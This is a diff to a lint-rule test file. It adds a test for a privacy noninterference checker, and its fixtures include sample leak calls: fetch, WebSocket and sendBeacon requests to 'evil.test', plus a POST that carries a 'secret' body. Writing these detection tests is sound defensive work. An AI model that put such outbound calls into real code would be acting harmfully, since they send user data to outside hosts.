@@ -14,6 +14,7 @@ import { checkNoDiscardedEffects } from "./effect/discard.mjs";
 import { checkFreerEncapsulation } from "./effect/encapsulation.mjs";
 import { checkInterpreterBoundary } from "./effect/interpreter.mjs";
 import { checkNoDirectIo } from "./effect/io.mjs";
+import { checkPrivacyNoninterference } from "./effect/privacy.mjs";
 import { checkEffectPurity } from "./effect/purity.mjs";
 import { checkEffectSignatures } from "./effect/signature.mjs";
 import { checkUnusedEffects } from "./effect/unused.mjs";
@@ -215,6 +216,25 @@ describe("Free Monad & Effect lint rules (fixture tests)", () => {
     );
     expect(checkTypedChannels([untyped]).length).toBe(1);
     expect(checkTypedChannels([typed])).toEqual([]);
+  });
+
+  it("privacy: enforces noninterference (GET-only omit fetch in opfs, bans body/POST/WebSocket/sendBeacon)", () => {
+    const unauthorizedFetch = parseFixture("src/app/api/leak.ts", 'fetch("https://evil.test");');
+    const postInOpfs = parseFixture(
+      "src/entities/ocr/api/cache/opfs.ts",
+      'fetch(url, { method: "POST", body: "secret", credentials: "omit" });',
+    );
+    const ws = parseFixture("src/app/api/ws.ts", 'new WebSocket("wss://evil.test");');
+    const beacon = parseFixture("src/app/api/b.ts", 'navigator.sendBeacon("https://evil.test");');
+    const safeOpfs = parseFixture(
+      "src/entities/ocr/api/cache/opfs.ts",
+      'fetch(url, { mode: "cors", credentials: "omit" });',
+    );
+    expect(checkPrivacyNoninterference([unauthorizedFetch]).length).toBe(1);
+    expect(checkPrivacyNoninterference([postInOpfs]).length).toBe(2);
+    expect(checkPrivacyNoninterference([ws]).length).toBe(1);
+    expect(checkPrivacyNoninterference([beacon]).length).toBe(1);
+    expect(checkPrivacyNoninterference([safeOpfs])).toEqual([]);
   });
 
   it("stale exception detection: reports when an exempted file has zero violations", () => {
